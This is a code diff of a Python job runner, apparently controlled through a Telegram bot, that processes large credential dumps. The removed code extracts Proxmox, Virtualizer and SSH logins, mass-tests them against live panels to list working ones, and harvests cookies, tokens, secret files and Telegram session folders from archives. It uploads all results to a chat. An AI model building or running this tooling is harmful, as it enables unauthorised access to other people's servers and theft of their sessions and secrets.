-        write_vps_all_report(str(rf), "SUMMARY",
-                              len(proxmox_hits), p_ok, p_inval, p_dead,
-                              len(virtl_hits), v_ok, v_inval, v_dead,
-                              ssh=ssh_entries)
-        st("vps_pack", 99, total=total, ok=len(p_ok) + len(v_ok))
-        sent = upload(str(rf),
-                      "🖥🧪 VPS ALL — Proxmox %s/%s · Virtualizer %s/%s reachable"
-                      % (len(p_ok), len(proxmox_hits), len(v_ok), len(virtl_hits)))
-        pw, vw = write_vps_all_working([e for (e, _n) in p_ok],
-                                       [e for (e, _n) in v_ok])
-        sent2 = upload(pw, "✅ VPS ALL — %s working Proxmox panels" % len(p_ok)) if pw else 0
-        sent3 = upload(vw, "✅ VPS ALL — %s working Virtualizer panels" % len(v_ok)) if vw else 0
-        # The SSH targets are only extracted, never verified, so they go into
-        # their own file: they must not look like a working result.
-        sf = write_ssh_list(str(OUT / "vps_all_ssh.txt"), ssh_entries,
-                             "VPS ALL — SSH TARGETS")
-        sent4 = upload(sf, "📋 VPS ALL — %s SSH targets (port 22 / 2222)" % len(ssh_entries)) if ssh_entries else 0
-        finish(task, "done", total=total, reach=len(p_ok) + len(v_ok),
-               invalid=len(p_inval) + len(v_inval), unreach=len(p_dead) + len(v_dead),
-               sent=1 if sent else 0, working=len(p_ok) + len(v_ok),
-               ssh=len(ssh_entries))
-        return
-
-    if kind == "ssh_extract":
-        # The extraction runs over a dump, so it belongs on the runner: a real
-        # dump is several gigabytes and is streamed there instead of being
-        # pulled into the bot process.
-        if task.get("url"):
-            arc = download(task["url"])
-            if arc is None:
-                finish(task, "error", err=_state.get("err") or "download failed")
-                return
-            path = str(arc)
-        elif task.get("file_id"):
-            path = tg_pull(task["file_id"], str(WORK / "ssh_extract_src.dat"))
-        else:
-            finish(task, "error", err="no source — send a dump link or a file"); return
-        st("scan", 96, msg="filtering the ssh lines (streamed)…", file=Path(path).name)
-        hits = ssh_hits(path)
-        if not hits:
-            finish(task, "error", err="no ssh host:port:user:pass lines in the source")
-            return
-        if stop():
-            finish(task, "cancelled"); return
-
-        rf = OUT / "ssh_extract_results.txt"
-        with open(rf, "w", encoding="utf-8", errors="ignore") as fh:
-            fh.write("=== SSH EXTRACT — SUMMARY ===\n"
-                     "Extracted : %d\n"
-                     "Ports     : %s\n"
-                     "Date      : %s\n\n"
-                     "=== SSH TARGETS ===\n%s" % (
-                         len(hits), ", ".join(SSH_PORTS),
-                         time.strftime("%Y-%m-%d %H:%M:%S"),
-                         "".join("%s:%s:%s:%s\n" % e for e in hits)))
-        lf = write_ssh_list(str(OUT / "ssh_extract.txt"), hits,
-                             "SSH — EXTRACTED TARGETS")
-        st("vps_pack", 99, total=len(hits))
-        sent = upload(str(rf), "📋 SSH EXTRACT — %d targets" % len(hits))
-        sent2 = upload(lf, "🔎 SSH — %d extracted targets (port 22 / 2222)" % len(hits))
-        finish(task, "done", total=len(hits), sent=1 if sent else 0,
-               working=len(hits))
-        return
-
-    if kind == "vps_verify":
-        if task.get("url"):
-            arc = download(task["url"])
-            if arc is None:
-                finish(task, "error", err=_state.get("err") or "download failed")
-                return
-            path = str(arc)
-        elif task.get("file_id"):
-            path = tg_pull(task["file_id"], str(WORK / "virtl_verify_src.dat"))
-        else:
-            finish(task, "error", err="no source — send a results link or a file"); return
-        st("scan", 96, msg="filtering the virtualizer lines (streamed)…", file=Path(path).name)
-        entries = virtl_hits(path)
-        if not entries:
-            finish(task, "error", err="no virtualizer url:user:pass lines in that file")
-            return
-        st("vps_login", 2, total=len(entries), valid=0, bad=0, errors=0)
-        valid, bad, errl = [], [], []
-        done = [0]
-        def _check(e):
-            res = virtl_login(e)
-            done[0] += 1
-            (valid if res[0] == "valid" else bad if res[0] == "bad" else errl).append((e, res[1], res[2]))
-            tick("vps_login", _vps_pct(done[0], len(entries)),
-                 total=len(entries), valid=len(valid), bad=len(bad), errors=len(errl),
-                 threads=VIRTL_CHECKS,
-                 speed="%0.1f/s" % (done[0] / max(0.5, time.time() - t0)),
-                 eta=ft((time.time() - t0) / max(1, done[0]) * (len(entries) - done[0])),
-                 elapsed=ft(time.time() - t0))
-        with ThreadPoolExecutor(max_workers=VIRTL_CHECKS) as ex:
-            list(ex.map(_check, entries))
-        if stop():
-            finish(task, "cancelled"); return
-        rp = OUT / "vps_verify_results.txt"
-        withvps = [x for x in valid if x[2] > 0]
-        rp.write_text(
-            "=== VPS VIRTUALIZER VERIFY — SUMMARY ===\n"
-            "Entries : %d\nValid   : %d\nValid+VPS: %d\nBad     : %d\nErrors  : %d\n"
-            "Date    : %s\n\n=== VALID OK ===\n%s\n=== VALID WITH VPS (>0) ===\n%s\n"
-            "=== BAD ===\n%s\n=== ERROR ===\n%s\n" % (
-                len(entries), len(valid), len(withvps), len(bad), len(errl),
-                time.strftime("%Y-%m-%d %H:%M:%S"),
-                "".join("%s:%s:%s  (vps=%d)\n" % (e[0], e[1], e[2], v) for (e, _n, v) in valid),
-                "".join("%s:%s:%s  (vps=%d)\n" % (e[0], e[1], e[2], v) for (e, _n, v) in withvps),
-                "".join("%s:%s:%s  (%s)\n" % (e[0], e[1], e[2], n) for (e, n, _v) in bad),
-                "".join("%s:%s:%s  (%s)\n" % (e[0], e[1], e[2], n) for (e, n, _v) in errl)))
-        st("vps_pack", 99, total=len(entries), valid=len(valid))
-        sent = upload(str(rp),
-                      "VPS VIRTUALIZER VERIFY — valid %s / bad %s / errors %s"
-                      % (len(valid), len(bad), len(errl)))
-        wf = write_working(str(OUT / "vps_verify_working.txt"),
-                            [(e[0], e[1], e[2]) for (e, _n, _v) in valid],
-                            "VPS VIRTUALIZER VERIFY")
-        sent2 = upload(wf, "✅ VPS VIRTUALIZER — %s working panels" % len(valid)) if wf else 0
-        finish(task, "done", total=len(entries), valid=len(valid),
-               bad=len(bad), errors=len(errl), sent=1 if sent else 0,
-               working=len(valid))
+               bad=len(bad), errors=len(err), sent=1 if sent else 0)
         return
 
     finish(task, "error", err="unknown vps kind %r" % kind)
-
-# ── batch mode (/batch_files): many files, one operation over all of them ───
-
-BATCH_DL_WORKERS = 5      # files pulled at the same time
-BATCH_SCAN_WORKERS = 64   # panels probed at the same time
-
-
-
-def prefer_direct(url, fallback):
-    """Return the direct origin only when it actually answers.
-
-    Relay tasks carry a direct public-IP link plus the Cloudflare tunnel link
-    as a fallback. The tunnel meters every connection and caps a transfer
-    near 10 MB/s, while the direct path is limited only by the relay's own
-    uplink. A dead direct origin (IP moved, port filtered) must never break a
-    job, so it is probed first and the tunnel is used when the probe fails.
-    """
-    url = (url or "").strip()
-    fallback = (fallback or "").strip()
-    if not url or not fallback or fallback == url:
-        return url
-    # The relay's first chunk after a restart is slow: the MTProto
-    # connections are cold and every session resolves the document once, so
-    # one range request can take 10-20 s before the first byte arrives. A
-    # short probe would reject a healthy direct origin and send the whole job
-    # through the metered tunnel, so probe with patience and one retry. The
-    # range is 1 KiB because the relay answers it from the same first chunk a
-    # real download would fetch.
-    last = ""
-    for attempt in range(2):
-        try:
-            r = requests.get(url, headers={"Range": "bytes=0-1023",
-                                           "User-Agent": "Mozilla/5.0"},
-                             timeout=(10, 35), stream=True)
-            ok = r.status_code in (200, 206)
-            r.close()
-            if ok:
-                if attempt:
-                    sys.stdout.write("direct origin ok on retry\n")
-                return url
-            last = "HTTP %s" % r.status_code
-        except Exception as e:
-            last = str(e)[:80]
-        if attempt == 0:
-            time.sleep(2)
-    sys.stdout.write("direct origin failed (%s), using tunnel\n" % last)
-    sys.stdout.flush()
-    return fallback
-
-
-def batch_download(files):
-    """Download every file of the batch with BATCH_DL_WORKERS parallel threads.
-
-    One aggregate progress line is published for the whole set: bytes pulled,
-    the total size and how many files are already on disk."""
-    dest = WORK / "batch"
-    dest.mkdir(parents=True, exist_ok=True)
-    t0 = time.time()
-
-    total_bytes = 0
-    for spec in files:
-        try:
-            total_bytes += int(spec.get("size") or 0)
-        except Exception:
-            pass
-
-    lock = threading.Lock()
-    done_bytes = [0]
-    done_files = [0]
-    paths = [None] * len(files)
-    errors = {}
-    last_file = [None]
-    last_byte = [time.time()]
-    stop_pub = threading.Event()
-    # The rate the card shows: measured over the last couple of seconds.
-    cur_rate = [0.0]
-
-    def publisher():
-        """One aggregate progress line for the whole set.
-
-        It runs on its own thread: the Telegram call must never block a
-        download thread, and the card has to move while the bytes flow --
-        not only once a file is finished."""
-        last_got = [0.0]
-        last_at = [time.time()]
-        while not stop_pub.is_set():
-            with lock:
-                got = done_bytes[0]
-                fin = done_files[0]
-                cur = last_file[0]
-                idle = time.time() - last_byte[0]
-            el = max(0.001, time.time() - t0)
-            # The rate is measured over the last few seconds, not since the
-            # start: a cumulative average starts at zero and keeps dragging
-            # the reading down long after the link is running at full speed.
-            now = time.time()
-            rate = 0.0
-            if now - last_at[0] >= 1.0:
-                rate = max(0.0, (got - last_got[0]) / (now - last_at[0]))
-                last_got[0] = got
-                last_at[0] = now
-            cur_rate[0] = rate
-            note = ""
-            if got == 0 and idle > 15:
-                note = "no bytes yet (%.0fs) — waiting for the relay" % idle
-            if total_bytes:
-                pct = int(got * 68 // total_bytes)
-            else:
-                pct = int(fin * 68 // max(1, len(files)))
-            tick("batch_download", min(pct, 68),
-                 files_done=fin, files_total=len(files),
-                 got=fs(got), total=fs(total_bytes) if total_bytes else "?",
-                 speed=(fs(rate) + "/s") if rate > 0 else "-",
-                 elapsed=ft(el),
-                 file=cur or "",
-                 note=note,
-                 batch_files="%d/%d" % (fin, len(files)),
-                 batch_total=fs(total_bytes) if total_bytes else "?")
-            stop_pub.wait(2.0)
-
-    def one(idx, spec):
-        url = prefer_direct(spec.get("url"), spec.get("fallback_url"))
-        if not url:
-            return
-        name = spec.get("name") or ""
-        try:
-            src, fname, fsize, err = resolve(url)
-        except Exception as e:
-            errors[idx] = str(e)[:90]
-            return
-        if err:
-            errors[idx] = str(err)[:90]
-            return
-        if not fname:
-            fname = name or ("file_%d.bin" % (idx + 1))
-        if not fsize:
-            try:
-                fsize = int(spec.get("size") or 0)
-            except Exception:
-                fsize = 0
-        # every file gets its own slot, so two files with the same name never
-        # fight over the same path
-        safe = re.sub(r"[\\/:*?\"<>|]+", "_", fname)[:80]
-        out_name = "%02d_%s" % (idx + 1, safe)
-
-        def cb(n, _i=idx):
-            with lock:
-                done_bytes[0] += n
-                last_file[0] = out_name
-                last_byte[0] = time.time()
-
-        path = fast_parallel_dl(src, dest, out_name, fsize, t0, progress_cb=cb)
-        if path and os.path.isfile(path):
-            paths[idx] = path
-        else:
-            # The download did not complete. The file on disk has the right
-            # length but holes in it, so it must not be scanned.
-            try:
-                (dest / out_name).unlink(missing_ok=True)
-            except Exception:
-                pass
-            errors[idx] = "download incomplete"
-        with lock:
-            done_files[0] += 1
-            got = done_bytes[0]
-            fin = done_files[0]
-            last_file[0] = out_name
-        el = max(0.001, time.time() - t0)
-        pct = int(got * 68 // total_bytes) if total_bytes else int(fin * 68 // max(1, len(files)))
-        tick("batch_download", min(pct, 68),
-             files_done=fin, files_total=len(files),
-             got=fs(got), total=fs(total_bytes) if total_bytes else "?",
-             speed=(fs(cur_rate[0]) + "/s") if cur_rate[0] > 0 else "-",
-             elapsed=ft(el), file=out_name,
-             batch_files="%d/%d" % (fin, len(files)),
-             batch_total=fs(total_bytes) if total_bytes else "?")
-
-    st("batch_download", 2, files_done=0, files_total=len(files),
-       got=fs(0), total=fs(total_bytes) if total_bytes else "?",
-       speed="-", elapsed="0s",
-       batch_files="0/%d" % len(files),
-       batch_total=fs(total_bytes) if total_bytes else "?")
-
-    pub = threading.Thread(target=publisher, daemon=True)
-    pub.start()
-    try:
-        with ThreadPoolExecutor(max_workers=BATCH_DL_WORKERS) as ex:
-            futs = [ex.submit(one, i, spec) for i, spec in enumerate(files)]
-            for f in as_completed(futs):
-                try:
-                    f.result()
-                except Exception as e:
-                    sys.stdout.write("batch download failed: %s\n" % e)
-                    sys.stdout.flush()
-    finally:
-        stop_pub.set()
-        time.sleep(0.1)
-    if stop():
-        return [], total_bytes, errors
-    got_paths = [p for p in paths if p]
-    return got_paths, total_bytes, errors
-
-
-def _batch_hits(paths, virtl=False):
-    """Panel lines of every file, deduplicated, with the file they came from."""
-    hits, seen = [], set()
-    for p in paths:
-        for e in (virtl_hits(p) if virtl else vps_hits(p)):
-            if e in seen:
-                continue
-            seen.add(e)
-            hits.append((os.path.basename(p), e))
-    return hits
-
-
-def batch_panels(task, paths, virtl=False, total_bytes=0):
-    """Scan every file for panels and probe them all — one combined report."""
-    t0 = time.time()
-    probe = virtl_probe if virtl else vps_probe
-    label = "VPS VIRTUALIZER" if virtl else "VPS PROMOX"
-
-    st("scan", 72, msg="filtering the panel lines (streamed)…",
-       files_total=len(paths))
-    found = _batch_hits(paths, virtl=virtl)
-    if not found:
-        finish(task, "error", err="no %s panel url:user:pass lines in the batch"
-               % ("virtualizer" if virtl else "proxmox"))
-        return
-
-    st("vps_probe", 74, total=len(found), ok=0, invalid=0, dead=0)
-    ok, inval, dead = [], [], []
-    done = [0]
-
-    def _probe(item):
-        src_file, e = item
-        res = probe(e)
-        done[0] += 1
-        (ok if res[0] == "ok" else inval if res[0] == "invalid" else dead).append((src_file, e, res[1]))
-        tick("vps_probe", 74 + done[0] * 24 // max(1, len(found)),
-             total=len(found), ok=len(ok), invalid=len(inval), dead=len(dead),
-             threads=BATCH_SCAN_WORKERS,
-             speed="%0.1f/s" % (done[0] / max(0.5, time.time() - t0)),
-             eta=ft((time.time() - t0) / max(1, done[0]) * (len(found) - done[0])),
-             elapsed=ft(time.time() - t0))
-
-    with ThreadPoolExecutor(max_workers=BATCH_SCAN_WORKERS) as ex:
-        list(ex.map(_probe, found))
-    if stop():
-        finish(task, "cancelled")
-        return
-
-    rf = OUT / ("%s_results.txt" % ("vps_virtl" if virtl else "vps_promox"))
-    with open(rf, "w", encoding="utf-8", errors="ignore") as fh:
-        fh.write("=== %s — BATCH SUMMARY ===\n"
-                 "Files       : %d\n"
-                 "Extracted   : %d\n"
-                 "Reachable   : %d\n"
-                 "Not %s : %d\n"
-                 "Dead        : %d\n"
-                 "Date        : %s\n\n"
-                 "=== REACHABLE ===\n%s\n"
-                 "=== NOT %s ===\n%s\n"
-                 "=== DEAD / UNREACHABLE ===\n%s\n" % (
-                     label, len(paths), len(found), len(ok),
-                     "VIRTUALIZER" if virtl else "PROXMOX", len(inval), len(dead),
-                     time.strftime("%Y-%m-%d %H:%M:%S"),
-                     "".join("%s:%s:%s  (%s)\n" % (e[0], e[1], e[2], src) for (src, e, _n) in ok),
-                     "VIRTUALIZER" if virtl else "PROXMOX",
-                     "".join("%s:%s:%s  (%s)  [%s]\n" % (e[0], e[1], e[2], n, src)
-                             for (src, e, n) in inval),
-                     "".join("%s:%s:%s  (%s)  [%s]\n" % (e[0], e[1], e[2], n, src)
-                             for (src, e, n) in dead)))
-
-    st("vps_pack", 99, total=len(found), ok=len(ok))
-    sent = upload(str(rf), "%s — reachable %s/%s panels from %s files"
-                  % (label, len(ok), len(found), len(paths)))
-    wf = write_working(str(OUT / ("%s_working.txt" % ("vps_virtl" if virtl else "vps_promox"))),
-                       [e for (_src, e, _n) in ok], label)
-    if wf:
-        upload(wf, "✅ %s — %s working panels" % (label, len(ok)))
-    finish(task, "done", total=len(found), reach=len(ok),
-           invalid=len(inval), unreach=len(dead), sent=1 if sent else 0,
-           files=len(paths), bytes=total_bytes, mode=task.get("mode"))
-
-
-def _batch_hits_all(paths):
-    """Both panel kinds out of every file of the batch.
-
-    Each file is read once and both kinds are collected from it, so a batch
-    never downloads or unpacks a file twice."""
-    proxmox, virtl = [], []
-    seen_p, seen_v = set(), set()
-    for p in paths:
-        p_hits, v_hits = vps_all_hits(p)
-        for e in p_hits:
-            if e in seen_p:
-                continue
-            seen_p.add(e)
-            proxmox.append((os.path.basename(p), e))
-        for e in v_hits:
-            if e in seen_v:
-                continue
-            seen_v.add(e)
-            virtl.append((os.path.basename(p), e))
-    return proxmox, virtl
-
-
-def batch_panels_all(task, paths, total_bytes=0):
-    """Scan every file of the batch for both panel kinds and probe them all."""
-    t0 = time.time()
-
-    st("scan", 72, msg="filtering the panel lines (streamed)…",
-       files_total=len(paths))
-    proxmox, virtl = _batch_hits_all(paths)
-    if not proxmox and not virtl:
-        finish(task, "error",
-               err="no proxmox or virtualizer panel url:user:pass lines in the batch")
-        return
-
-    total = len(proxmox) + len(virtl)
-    st("vps_probe", 74, total=total, ok=0, invalid=0, dead=0)
-    p_ok, p_inval, p_dead = [], [], []
-    v_ok, v_inval, v_dead = [], [], []
-    done = [0]
-
-    def _probe(item):
-        kindname, src_file, e = item
-        res = vps_probe(e) if kindname == "proxmox" else virtl_probe(e)
-        done[0] += 1
-        if kindname == "proxmox":
-            (p_ok if res[0] == "ok" else p_inval if res[0] == "invalid" else p_dead).append((src_file, e, res[1]))
-        else:
-            (v_ok if res[0] == "ok" else v_inval if res[0] == "invalid" else v_dead).append((src_file, e, res[1]))
-        tick("vps_probe", 74 + done[0] * 24 // max(1, total),
-             total=total, ok=len(p_ok) + len(v_ok),
-             invalid=len(p_inval) + len(v_inval), dead=len(p_dead) + len(v_dead),
-             threads=BATCH_SCAN_WORKERS,
-             speed="%0.1f/s" % (done[0] / max(0.5, time.time() - t0)),
-             eta=ft((time.time() - t0) / max(1, done[0]) * (total - done[0])),
-             elapsed=ft(time.time() - t0))
-
-    with ThreadPoolExecutor(max_workers=BATCH_SCAN_WORKERS) as ex:
-        list(ex.map(_probe,
-                    [("proxmox", src, e) for (src, e) in proxmox] +
-                    [("virtl", src, e) for (src, e) in virtl]))
-    if stop():
-        finish(task, "cancelled")
-        return
-
-    rf = OUT / "vps_all_results.txt"
-    src_map = {}
-    for (src, e, _n) in list(p_ok) + list(p_inval) + list(p_dead) + list(v_ok) + list(v_inval) + list(v_dead):
-        src_map.setdefault(e, src)
-    write_vps_all_report(str(rf), "BATCH SUMMARY",
-                          len(proxmox),
-                          [(e, n) for (_s, e, n) in p_ok],
-                          [(e, n) for (_s, e, n) in p_inval],
-                          [(e, n) for (_s, e, n) in p_dead],
-                          len(virtl),
-                          [(e, n) for (_s, e, n) in v_ok],
-                          [(e, n) for (_s, e, n) in v_inval],
-                          [(e, n) for (_s, e, n) in v_dead],
-                          extra_lines=("Files              : %d" % len(paths),),
-                          src_of=lambda e: src_map.get(e, "?"))
-
-    st("vps_pack", 99, total=total, ok=len(p_ok) + len(v_ok))
-    sent = upload(str(rf),
-                  "🖥🧪 VPS ALL — Proxmox %s/%s · Virtualizer %s/%s reachable"
-                  % (len(p_ok), len(proxmox), len(v_ok), len(virtl)))
-    pf, vf = write_vps_all_working([e for (_src, e, _n) in p_ok],
-                                   [e for (_src, e, _n) in v_ok])
-    if pf:
-        upload(pf, "✅ VPS ALL — %s working Proxmox panels" % len(p_ok))
-    if vf:
-        upload(vf, "✅ VPS ALL — %s working Virtualizer panels" % len(v_ok))
-    finish(task, "done", total=total, reach=len(p_ok) + len(v_ok),
-           invalid=len(p_inval) + len(v_inval), unreach=len(p_dead) + len(v_dead),
-           sent=1 if sent else 0, files=len(paths), bytes=total_bytes,
-           mode=task.get("mode"))
-
-
-def batch_ssh_extract(task, paths, total_bytes=0):
-    """Extract the SSH targets of every file of the batch."""
-    t0 = time.time()
-
-    st("scan", 72, msg="filtering the ssh lines (streamed)…",
-       files_total=len(paths))
-    hits = []
-    seen = set()
-    for path in paths:
-        for e in ssh_hits(path):
-            if e in seen:
-                continue
-            seen.add(e)
-            hits.append(e)
-    if not hits:
-        finish(task, "error",
-               err="no ssh host:port:user:pass lines in the batch")
-        return
-
-    rf = OUT / "ssh_extract_results.txt"
-    with open(rf, "w", encoding="utf-8", errors="ignore") as fh:
-        fh.write("=== SSH EXTRACT — BATCH SUMMARY ===\n"
-                 "Files     : %d\n"
-                 "Extracted : %d\n"
-                 "Ports     : %s\n"
-                 "Date      : %s\n\n"
-                 "=== SSH TARGETS ===\n%s" % (
-                     len(paths), len(hits), ", ".join(SSH_PORTS),
-                     time.strftime("%Y-%m-%d %H:%M:%S"),
-                     "".join("%s:%s:%s:%s\n" % e for e in hits)))
-    lf = write_ssh_list(str(OUT / "ssh_extract.txt"), hits,
-                         "SSH — EXTRACTED TARGETS")
-
-    st("vps_pack", 99, total=len(hits))
-    sent = upload(str(rf), "📋 SSH EXTRACT — %d targets" % len(hits))
-    upload(lf, "🔎 SSH — %d extracted targets (port 22 / 2222)" % len(hits))
-    finish(task, "done", total=len(hits), sent=1 if sent else 0,
-           files=len(paths), bytes=total_bytes, mode=task.get("mode"))
-
-
-def batch_extract(task, paths, total_bytes=0):
-    """Extract every archive of the batch, then search the whole set at once."""
-    passwords = task.get("passwords") or []
-    root = WORK / "bex"
-    shutil.rmtree(root, ignore_errors=True)
-    root.mkdir(parents=True, exist_ok=True)
-
-    opened = 0
-    for i, p in enumerate(paths):
-        if stop():
-            finish(task, "cancelled")
-            return
-        st("extract", 72 + int(i * 8 / max(1, len(paths))),
-           msg="extracting %s" % os.path.basename(p),
-           files_done=i, files_total=len(paths))
-        ok, why = extract(p, root / ("%02d" % i), passwords)
-        if ok:
-            opened += 1
-        else:
-            sys.stdout.write("extract failed for %s: %s\n" % (p, why))
-            sys.stdout.flush()
-    if not opened:
-        finish(task, "error", err="no archive of the batch could be extracted")
-        return
-    if stop():
-        finish(task, "cancelled")
-        return
-
-    packed, auths = search_pack(root, bool(task.get("auth")))
-    if stop():
-        shutil.rmtree(WORK, ignore_errors=True)
-        finish(task, "cancelled")
-        return
-    sent, failed, links = deliver(packed, task)
-
-    tok_zip, tok_total = None, 0
-    toks = find_tokens([root])
-    if toks:
-        tok_zip, tok_total = pack_tokens(toks)
-    tok_parts, tok_link = 0, None
-    if tok_zip:
-        def tok_cap(size, idx, count, tot, split):
-            return (f"{gold_header('TOKEN FILES', esc('%d found' % tok_total))}\n{THIN}\n"
-                    f"🎟 {bold('Files')}    {code(tok_total)} × {code('tokens.txt')}\n"
-                    + ship_note(idx, count, size, tot, split, "tokens.zip"))
-        tok_parts, tok_link = ship(tok_zip, tok_cap)
-        if tok_link:
-            links["tokens"] = tok_link
-
-    js_zip, js_total = None, 0
-    if task.get("json"):
-        jsf = find_json([root])
-        if jsf:
-            js_zip, js_total = pack_json(jsf)
-    js_parts, js_link = 0, None
-    if js_zip:
-        def js_cap(size, idx, count, tot, split):
-            return (f"{gold_header('JSON FILES', esc('%d found' % js_total))}\n{THIN}\n"
-                    f"🗂 {bold('Files')}    {code(js_total)} × {code('.json')}\n"
-                    + ship_note(idx, count, size, tot, split, "json_files.zip"))
-        js_parts, js_link = ship(js_zip, js_cap)
-        if js_link:
-            links["json"] = js_link
-
-    sec_zip, sec_total = None, 0
-    secf = find_secrets([root])
-    if secf:
-        sec_zip, sec_total = pack_secrets(secf)
-    sec_parts, sec_link = 0, None
-    if sec_zip:
-        def sec_cap(size, idx, count, tot, split):
-            return (f"{gold_header('SECRET FILES', esc('%d found' % sec_total))}\n{THIN}\n"
-                    f"🗝 {bold('Files')}    {code(sec_total)} secret files\n"
-                    + ship_note(idx, count, size, tot, split, "secrets.zip"))
-        sec_parts, sec_link = ship(sec_zip, sec_cap)
-        if sec_link:
-            links["secrets"] = sec_link
-
-    ck = check_auths(auths) if (task.get("authcheck") and auths) else {}
-    shutil.rmtree(WORK, ignore_errors=True)
-    st("done", 100, job=task.get("job"), vm=SPECS)
-    finish(task, "done", found=packed, cookies=sum(packed.values()), sent=sent,
-           failed=failed, links=links, auth=len(auths) if task.get("auth") else 0,
-           td_total=0, td_parts=0, td_via=None,
-           tok_total=tok_total, tok_parts=tok_parts,
-           js_total=js_total, js_parts=js_parts,
-           sec_total=sec_total, sec_parts=sec_parts, files=len(paths),
-           bytes=total_bytes, mode=task.get("mode"), **ck)
-
-
-def process_batch(task):
-    """One operation over every file of the batch."""
-    global CHAT
-    mode = task.get("mode") or "vps_promox"
-    CHAT = task.get("chat")
-    PB[0], PB[2], PB[3] = 0.0, time.time(), 0
-    PB[1] = task.get("msg")
-    (OUT / "cancel.flag").unlink(missing_ok=True)
-
-    files = task.get("files") or []
-    st("queued", 0, job=task.get("job"), vm=SPECS, kind="batch", mode=mode)
-    if not files:
-        finish(task, "error", err="the batch carried no files")
-        return
-
-    paths, total_bytes, errors = batch_download(files)
-    if stop():
-        finish(task, "cancelled", err="cancelled")
-        return
-    if not paths:
-        detail = "; ".join("%s: %s" % (files[k].get("name") or k, v)
-                           for k, v in list(errors.items())[:3])
-        finish(task, "error", err="every file failed to download"
-               + (" (%s)" % detail if detail else ""))
-        return
-
-    if mode == "vps_promox":
-        batch_panels(task, paths, virtl=False, total_bytes=total_bytes)
-    elif mode == "vps_virtl":
-        batch_panels(task, paths, virtl=True, total_bytes=total_bytes)
-    elif mode == "vps_all":
-        batch_panels_all(task, paths, total_bytes=total_bytes)
-    elif mode == "ssh_extract":
-        batch_ssh_extract(task, paths, total_bytes=total_bytes)
-    elif mode == "extract":
-        batch_extract(task, paths, total_bytes=total_bytes)
-    else:
-        finish(task, "error", err="unknown batch mode %r" % mode)
-
 
 def process(task):
     """Run one job inside this long-lived VM."""
@@ -4018,8 +2165,8 @@ def process(task):
     td_parts, td_link, td_via = 0, None, None
     if td_zip:
         td_size = td_zip.stat().st_size
-        td_sub = esc('%d folder%s found' % (td_total, '' if td_total == 1 else 's'))
-        td_head = (f"{gold_header('TDATA FOUND', td_sub)}\n{THIN}\n"
+        td_head = (f"{gold_header('TDATA FOUND', esc('%d folder%s found'
+                    % (td_total, '' if td_total == 1 else 's')))}\n{THIN}\n"
                    f"🗃 {bold('Folders')}  {code(td_total)}\n"
                    f"📦 {bold('Size')}     {code(fs(td_size))}\n")
         td_tail = (f"🗂 {bold('Layout')}    plain folder trees inside the zip — "
@@ -4163,17 +2310,12 @@ def main():
     OUT.mkdir(parents=True, exist_ok=True)
     global SPECS
     SPECS = vm_specs()
-    # The task may arrive encrypted (the bot seals it with the
-    # RUNNER_TASK_KEY, the workflow opens it with the repository secret of the
-    # same name). _TASK_ is the unsealed version.
-    task = dict(_TASK_) if _TASK_ else {}
-    if task.get("url") and task.get("fallback_url"):
-        task["url"] = prefer_direct(task.get("url"), task.get("fallback_url"))
-    if task.get("kind") in ("vps_promox", "vps_check", "vps_virtl", "vps_verify", "vps_all", "ssh_extract"):
+    try:
+        task = json.loads(os.environ.get("TASK") or "{}")
+    except Exception:
+        task = {}
+    if task.get("kind") in ("vps_promox", "vps_check"):
         process_vps(task)
-        return
-    if task.get("kind") == "batch":
-        process_batch(task)
         return
     if not task.get("url"):
         st("error", err="runner started without a task")
